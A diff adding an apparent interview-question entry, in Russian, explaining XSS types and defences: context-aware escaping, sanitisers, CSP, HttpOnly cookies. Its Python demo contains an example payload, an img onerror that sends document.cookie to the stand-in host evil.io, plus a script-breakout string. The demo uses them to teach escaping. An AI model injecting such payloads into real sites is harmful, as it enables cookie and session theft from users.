@@ -1,0 +1,64 @@
+slug: web-xss-basics
+title: "Что такое XSS, какие бывают виды и как от него защищаться?"
+category: web-apis
+difficulty: easy
+companies: []
+question:
+  - p: "Расскажите, что такое межсайтовый скриптинг (XSS): чем отличаются stored, reflected и DOM-based XSS, что может сделать атакующий и какие меры защиты применяются на бэкенде и во фронтенде."
+hints:
+  - "Браузер не отличает «скрипт, который написал разработчик» от «скрипта, который пришёл в комментарии пользователя», если оба оказались в HTML страницы. Где граница между данными и кодом?"
+  - "1. Суть: пользовательские данные исполняются как код в контексте вашего сайта.\n2. Виды: stored, reflected, DOM-based — откуда приходит полезная нагрузка.\n3. Защита: экранирование по контексту, шаблонизаторы с автоэкранированием, санитизация HTML.\n4. Эшелоны: CSP, HttpOnly-cookie, `Content-Type` у JSON-ответов."
+answer:
+  - p: "XSS — уязвимость, при которой данные от пользователя попадают на страницу без экранирования и браузер выполняет их как JavaScript в контексте вашего сайта. Скрипт атакующего может делать запросы от имени пользователя, читать данные со страницы и токены из localStorage, подменять интерфейс. Основная защита — экранировать вывод с учётом контекста (HTML, атрибут, JS, URL); дополнительные эшелоны — Content Security Policy и HttpOnly-cookie."
+  - h: "Виды XSS"
+  - p: |
+      | Вид | Откуда payload | Пример |
+      |---|---|---|
+      | Stored | из БД сайта | комментарий, имя профиля |
+      | Reflected | из запроса | `?q=<script>` в поиске |
+      | DOM-based | из URL в JS-коде | `innerHTML = location.hash` |
+  - p: "Stored опаснее всего: payload сохраняется и срабатывает у каждого, кто откроет страницу, включая админов в админке. Reflected требует, чтобы жертва открыла подготовленную ссылку. DOM-based вообще не проходит через сервер: уязвим фронтенд-код, который кладёт данные из URL в `innerHTML`, `document.write` или `eval`."
+  - diagram: |
+      sequenceDiagram
+        participant A as Атакующий
+        participant S as Сайт
+        participant V as Браузер жертвы
+        A->>S: комментарий с img onerror=...
+        S->>S: сохранил как есть
+        V->>S: открыл страницу
+        S-->>V: HTML с комментарием без экранирования
+        V->>V: выполнил скрипт в origin сайта
+        V->>A: данные и запросы от имени жертвы
+    caption: "Stored XSS: сайт сам раздаёт вредный код своим пользователям."
+  - h: "Экранирование по контексту"
+  - code: |
+      import html
+      import json
+
+      comment = '<img src=x onerror="fetch(\'//evil.io/?c=\'+document.cookie)">'
+
+      # 1. Подстановка в HTML как есть: браузер выполнит onerror
+      print("<p>" + comment + "</p>")
+
+      # 2. Экранирование для HTML-контекста: теперь это просто текст
+      print("<p>" + html.escape(comment) + "</p>")
+
+      # 3. Внутри <script> нужен другой контекст: JSON и экранирование '<'
+      name = "</script><script>alert(1)</script>"
+      safe = json.dumps(name).replace("<", "\\u003c")
+      print(f"<script>const user = {safe};</script>")
+    lang: python
+    runnable: true
+    expect: |
+      <p><img src=x onerror="fetch('//evil.io/?c='+document.cookie)"></p>
+      <p>&lt;img src=x onerror=&quot;fetch(&#x27;//evil.io/?c=&#x27;+document.cookie)&quot;&gt;</p>
+      <script>const user = "\u003c/script>\u003cscript>alert(1)\u003c/script>";</script>
+  - p: "Правильное экранирование зависит от того, куда вставляются данные. `html.escape` подходит для текста и атрибутов в кавычках, но не для `<script>`, обработчиков `onclick` и URL: `href=\"javascript:...\"` пройдёт любое HTML-экранирование, поэтому схемы URL проверяют по allowlist (`http`, `https`). На практике экранирование делает шаблонизатор (Jinja2 с autoescape, React по умолчанию), а опасные места — `|safe`, `dangerouslySetInnerHTML`, `innerHTML` — ищут на ревью. Если пользователю нужно разрешить HTML (редактор с форматированием), его пропускают через санитайзер вроде `nh3` или DOMPurify с allowlist тегов."
+  - h: "Дополнительные эшелоны"
+  - p: "- **Content Security Policy:** заголовок `Content-Security-Policy: script-src 'self'` запрещает inline-скрипты и скрипты с чужих доменов; даже найденная XSS не выполнится. Строгая CSP с nonce — самая сильная мера после экранирования.\n- **HttpOnly-cookie:** скрипт не украдёт сессию, хотя может действовать от имени пользователя, пока страница открыта.\n- **API отдаёт JSON с `Content-Type: application/json`** и `X-Content-Type-Options: nosniff`, чтобы браузер не интерпретировал ответ как HTML."
+  - warning: "Валидация на входе («уберём `<script>` из комментария») — не защита: payload-ов тысячи (`<svg onload>`, `<img onerror>`, разные кодировки), а одни и те же данные выводятся в разных контекстах. Храните данные как есть и экранируйте при выводе."
+  - info: "Уточняющие вопросы интервьюера: почему токен в localStorage при XSS теряется сразу, а с HttpOnly-cookie — нет; что такое `strict-dynamic` в CSP; может ли XSS быть в JSON API (да, если клиент вставляет ответ в `innerHTML` или ответ отдаётся как `text/html`)."
+sources:
+  - https://owasp.org/www-community/attacks/xss/
+  - https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html
+  - https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP
